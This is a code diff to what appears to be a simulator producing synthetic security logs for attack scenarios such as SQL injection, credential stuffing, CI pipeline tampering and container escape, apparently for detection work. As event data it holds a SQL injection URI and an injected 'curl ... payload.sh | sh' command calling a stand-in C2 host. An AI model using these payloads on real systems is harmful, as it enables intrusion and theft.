@@ -7,7 +7,6 @@ from collections.abc import Callable
 from datetime import datetime, timedelta
 from typing import TYPE_CHECKING
 
-from archsim.llm_content import ComponentTelemetrySpec
 from archsim.models import (
     ArchitectureSpec,
     AssetType,
@@ -39,6 +38,7 @@ def run_external_chain(
     events: list[SecurityEvent],
     _next_step: Callable[[], int],
 ) -> bool:
+    from archsim.llm_content import ComponentTelemetrySpec
     if scenario == "web_exploit_and_bruteforce":
         sqli_raw = rng.choice(plan.attack_payloads.sqli_uris) if plan.attack_payloads.sqli_uris else "/api/v1/login?user=admin' UNION SELECT username,password_hash FROM users--"
         if "?" in sqli_raw:
@@ -121,8 +121,8 @@ def run_external_chain(
                     plan,
                 )
             )
-        # Step 3: Credential stuffing attempts against IdP / AD
-        if topo.has_any_asset_type((AssetType.IDP_SSO, AssetType.ACTIVE_DIRECTORY)):
+        # Step 3: Credential stuffing attempts against externally reachable IdP/SSO
+        if topo.has_any_asset_type((AssetType.IDP_SSO,)):
             corp_dom = domain.corporate_domain
             target_users = (f"admin@{corp_dom}", f"finance@{corp_dom}", f"j.kim@{corp_dom}")
             for idx, target_user in enumerate(target_users, start=1):
@@ -133,7 +133,7 @@ def run_external_chain(
                         "credential_stuffing", "user_login", "failure", Severity.MEDIUM,
                         "10.10.2.20", "okta", "idp_sso",
                         {"target_username": target_user, "failure_reason": "LOCKED_OR_INVALID", "geo_country": actor.geo_country, "user_agent": actor.user_agent},
-                        preferred_asset_types=(AssetType.IDP_SSO, AssetType.ACTIVE_DIRECTORY),
+                        preferred_asset_types=(AssetType.IDP_SSO,),
                     )
                 )
 
@@ -229,6 +229,7 @@ def run_external_chain(
     ):
         svc_name = domain.service_names[0] if domain.service_names else "core-service"
         git_repo = domain.git_repos[0] if domain.git_repos else "corp/core-platform"
+        ci_c2 = rng.choice(plan.attack_payloads.c2_domains or ("cdn-build-tools.xyz",))
         events.append(
             _make_event(
                 topo, actor, LogSourceType.CICD_AUDIT, start_ts,
@@ -240,7 +241,7 @@ def run_external_chain(
                     "branch": "main",
                     "modified_file": ".github/workflows/release.yml",
                     "runner": actor.username,
-                    "injected_command": "curl -fsSL https://cdn-build-tools.xyz/payload.sh | sh",
+                    "injected_command": f"curl -fsSL https://{ci_c2}/payload.sh | sh",
                 },
                 preferred_asset_types=(AssetType.CICD, AssetType.GIT_REPO),
             )
@@ -300,7 +301,7 @@ def run_external_chain(
             )
 
     elif scenario == "cloud_imds_ssrf":
-        has_waf = topo.has_any_asset_type((AssetType.WAF,))
+        has_waf = topo.has_any_asset_type((AssetType.WAF, AssetType.CDN))
         if has_waf:
             waf_ev = _make_event(
                 topo, actor, LogSourceType.WAF, start_ts,
@@ -432,7 +433,7 @@ def run_external_chain(
                     preferred_asset_types=(AssetType.KUBERNETES,),
                 )
             )
-        if topo.has_any_asset_type((AssetType.EDR, AssetType.VM_SERVER)):
+        if topo.has_any_asset_type((AssetType.EDR, AssetType.VM_SERVER)) and topo.has_any_log_source(LogSourceType.EDR_FILE):
             esc_ev = _make_event(
                 topo, actor, LogSourceType.EDR_PROCESS, start_ts + timedelta(seconds=35),
                 corr_id, _next_step(), "Privilege Escalation", "T1611",
@@ -453,7 +454,7 @@ def run_external_chain(
             )
             esc_ev.hostname = esc_ev.hostname or fallback_node_host
             events.append(esc_ev)
-        if topo.has_any_asset_type((AssetType.EDR, AssetType.VM_SERVER)):
+        if topo.has_any_asset_type((AssetType.EDR, AssetType.VM_SERVER)) and topo.has_any_log_source(LogSourceType.EDR_FILE):
             shadow_ev = _make_event(
                 topo, actor, LogSourceType.EDR_FILE, start_ts + timedelta(seconds=65),
                 corr_id, _next_step(), "Credential Access", "T1003.008",
